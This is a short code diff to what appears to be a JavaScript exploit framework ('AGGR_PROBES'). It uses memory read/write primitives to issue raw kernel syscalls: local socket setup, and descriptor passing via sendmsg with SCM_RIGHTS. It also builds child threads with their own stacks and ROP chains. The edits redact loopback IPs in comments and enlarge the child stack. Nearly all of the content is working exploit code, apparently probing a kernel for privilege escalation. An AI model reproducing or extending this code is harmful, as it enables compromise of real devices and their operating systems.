@@ -1385,10 +1385,10 @@ var AGGR_PROBES = {
     var seq = [
       A.syscall(97, [2, 1, 0]),      // 0 socket -> 5
       A.syscall(92, [5, 4, 4]),      // 1 fcntl(5, F_SETFL, O_NONBLOCK)
-      A.syscall(104, [5, sa, 16]),   // 2 bind(5, 127.0.0.1:PORT)
+      A.syscall(104, [5, sa, 16]),   // 2 bind(5, <redacted-ip>:PORT)
       A.syscall(106, [5, 4]),        // 3 listen(5, 4)
       A.syscall(97, [2, 1, 0]),      // 4 socket -> 6
-      A.syscall(98, [6, sa, 16]),    // 5 connect(6, 127.0.0.1:PORT)
+      A.syscall(98, [6, sa, 16]),    // 5 connect(6, <redacted-ip>:PORT)
       A.syscall(30, [5, 0, 0])       // 6 accept(5) -> 7 (EAGAIN if none)
     ];
     var n = (A.spec && A.spec.calls) ? A.spec.calls : seq.length;
@@ -1612,10 +1612,10 @@ var AGGR_PROBES = {
       A.write8(usin + 6, 1);   A.write8(usin + 7, 219);
       // ---- child factory: own stack, TLS, param block and ROP chain ----
       var mkChild = function (steps) {
-        var STACK = 0x1000;
+        var STACK = 0x2000;
         var stack = A.malloc(STACK);
         A.zero(stack, STACK);
-        var L = stack + STACK - 0x600;
+        var L = stack + STACK - 0x1000;
         for (var j = 0; j < STACK; j += 8) A.write64(stack + j, L);
         var q = 0;
         var em = function (v) { A.write64(L + q, v); q += 8; };
@@ -2078,7 +2078,7 @@ var AGGR_PROBES = {
       }
       A.push(A.syscall(135, [1, 1, 0, sv])); // socketpair first -> 5,8 (measured)
       A.push(A.syscall(97, [2, 1, 0]));      // socket -> 9
-      A.push(A.syscall(104, [9, sa, 16]));   // bind 127.0.0.1:0x8431
+      A.push(A.syscall(104, [9, sa, 16]));   // bind <redacted-ip>:0x8431
       A.push(A.syscall(28, [5, msg, 0]));    // sendmsg on 5 with SCM_RIGHTS[9]
       A.push(A.syscall(6, [9]));             // close the TCP fd
       A.push(A.syscall(97, [2, 1, 0]));      // socket -> 9 again
